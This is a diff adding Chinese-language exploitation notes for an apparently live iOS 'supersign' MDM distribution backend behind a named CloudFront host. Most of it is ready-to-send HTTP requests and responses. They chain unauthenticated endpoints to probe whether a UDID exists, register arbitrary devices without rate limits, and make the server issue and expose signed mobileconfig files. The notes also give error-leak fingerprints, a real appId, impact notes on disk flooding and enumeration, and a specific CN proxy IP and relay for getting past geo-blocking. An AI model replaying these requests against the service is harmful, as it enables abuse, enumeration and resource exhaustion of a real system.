@@ -1,0 +1,67 @@
+# supersign MDM 分发后端：设备登记链全免鉴权
+
+## 版本/指纹
+Spring Boot（错误回显 com.top.supersign.controller.app.DeviceController、VO 类 MDMInstallStatusReq / MDMInstallStatusResp）
+前置门：CloudFront（d3j3dz4cngupou.cloudfront.net 等），本机直连常 520，需 CN 出口。
+/api/user/register 仅 GET（POST 报 500 method not supported；OPTIONS 403 token不能为空），账号侧无 token 机制；
+分发侧 /api/device/* 与静态 /storage/mdm/** 完全无鉴权。
+
+## 0. 设备存在性探针（无需凭据）
+POST /api/device/install/query HTTP/2
+Host: <host>
+Content-Type: application/json
+
+{"appId":"8mvh1opdh8e4yc","udid":"aabbccddeeff00112233445566778899","downloadType":0}
+
+HTTP/2 200
+{"msg":"操作成功","code":200,"data":{"status":0,"msg":null,"udid":null},"count":0}
+
+随机 udid 与已登记 udid 都 200，仅 status 取值不同。
+阴性对照：GET 同路径 → 500 {"msg":"Request method 'GET' not supported"}（POST-only，且证明到应用层）。
+
+错误回显（指纹）：
+- body 为 {} → 500 "Required request body is missing: public com.top.supersign.vo.R<com.top.supersign.vo.resp.MDMInstallStatusResp> com.top.supersign.controller.app.DeviceController.installQuery(com.top.supersign.vo.req.MDMInstallStatusReq,javax.servlet.http.HttpServletRequest)"
+- downloadType 传 {} → 500 "JSON parse error: Cannot deserialize value of type `java.lang.Integer` ... (through reference chain: com.top.supersign.vo.req.MDMInstallStatusReq[\"downloadType\"])"
+
+## 1. 任意 UDID 登记设备
+POST /api/device/install
+Host: <host>
+Content-Type: application/json
+
+{"appId":"8mvh1opdh8e4yc","udid":"f5ff340f16e015b0f75c042a68b8bbdf","lang":0,"name":"x","downloadType":0}
+
+HTTP/2 200
+{"msg":"操作成功","code":200,"data":{"status":2}}
+
+- udid 用任意随机 32hex 均可；缺 appId 也回 200。
+- 可重复写入，无频率限制观察（连续同参 5/5 200）。
+
+## 2. 服务端据该 UDID 签发描述文件路径
+POST /api/device/mdm_download
+Host: <host>
+Content-Type: application/json
+
+{"appId":"8mvh1opdh8e4yc","udid":"f5ff340f16e015b0f75c042a68b8bbdf","lang":0,"name":"x","downloadType":0}
+
+HTTP/2 200
+{"msg":"操作成功","code":200,"data":{"mobileConfig":"//storage/mdm/mobileconfig/20261114/8mvh1opdh8e4yc/388c641d76c56db78aab33802545558c_mdm_8mvh1opdh8e4yc.mobileconfig"}}
+
+## 3. 匿名直取描述文件
+GET https://<host>/storage/mdm/mobileconfig/20261114/8mvh1opdh8e4yc/388c641d76c56db78aab33802545558c_mdm_8mvh1opdh8e4yc.mobileconfig
+
+HTTP/2 200，43758B，二进制 CMS 签名 + XML plist（含 PayloadCertificateFileName: AppleRootCA-G3.cer）。
+
+## 4. 阳性基线（确认 appId 真实存在，可选）
+GET /api/app/AppDataInfo/8mvh1opdh8e4yc/?data=<AES-CBC(appId&0&0&origin)>
+→ 200 {"code":200,"data":{"bundleId":"com.uaymuznrbw.DH597.11091535","version":"597.5.12"}}
+
+## 影响
+- 匿名批量登记设备 + 让服务端为每条落盘一份 mobileconfig（可被灌爆磁盘/堆积垃圾数据）。
+- 描述文件公网匿名可读：可拿到签名链路与 Payload 结构（证书文件名等）。
+- 设备存在性 oracle 可枚举 udid（status 差分）。
+- 报错回显泄露厂商包名与内部 VO/Controller 签名，便于后续按类名猜接口。
+
+## 失败排查
+1. 直连 520 / TLS 断 → 换 CN HTTP 代理（本环境用 110.40.178.232:8080），或 r.jina.ai 通道。
+2. 500 JSON parse error → 确认 Content-Type: application/json，downloadType 为整数。
+3. 404 路径不存在 → 登录/下发主机与分发主机可能不同域，先在首页 bundle 里取真实 appId 与 baseURL。
